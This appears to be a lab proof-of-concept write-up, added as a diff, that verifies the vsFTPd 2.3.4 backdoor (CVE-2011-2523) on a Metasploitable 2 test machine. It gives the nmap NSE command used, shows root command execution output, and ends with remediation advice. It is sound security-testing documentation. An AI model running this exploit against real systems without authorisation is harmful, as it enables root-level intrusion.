@@ -1,0 +1,72 @@
+PROOF OF CONCEPT 01
+===================
+
+TITLE:
+vsFTPd 2.3.4 Backdoor - Remote Command Execution
+
+TARGET:
+Metasploitable 2
+IP: 192.168.56.102
+
+VULNERABILITY:
+vsFTPd 2.3.4 Backdoor
+
+CVE:
+CVE-2011-2523
+
+AFFECTED SERVICE:
+FTP
+Port: 21/tcp
+
+OBJECTIVE:
+To verify whether the target FTP service is affected
+by the known vsFTPd 2.3.4 backdoor vulnerability.
+
+TOOLS:
+Kali Linux
+Nmap
+Nmap NSE script: ftp-vsftpd-backdoor
+
+TEST COMMAND:
+nmap -n -p 21 --script ftp-vsftpd-backdoor 192.168.56.102
+
+PROCEDURE:
+1. Confirm that the target is reachable.
+2. Identify the FTP service running on port 21.
+3. Execute the Nmap ftp-vsftpd-backdoor NSE script.
+4. Examine the script output.
+
+OBSERVED RESULT:
+Nmap reported:
+
+State: VULNERABLE (Exploitable)
+
+Shell command:
+id
+
+Result:
+uid=0(root) gid=0(root)
+
+RESULT:
+The test demonstrated remote command execution
+with root privileges on the target.
+
+SECURITY IMPACT:
+An attacker could potentially gain complete control
+of a vulnerable system.
+
+EVIDENCE:
+06_Screenshots/E006_vsftpd_backdoor_validation.png
+
+RELATED FINDING:
+03_Vulnerability_Scans/vsftpd_backdoor_CVE-2011-2523.txt
+
+LIMITATIONS:
+Only the id command was demonstrated.
+No additional commands or system modifications
+were performed.
+
+RECOMMENDATION:
+Remove the backdoored version and install software
+from a trusted source. Investigate the system for
+possible compromise.
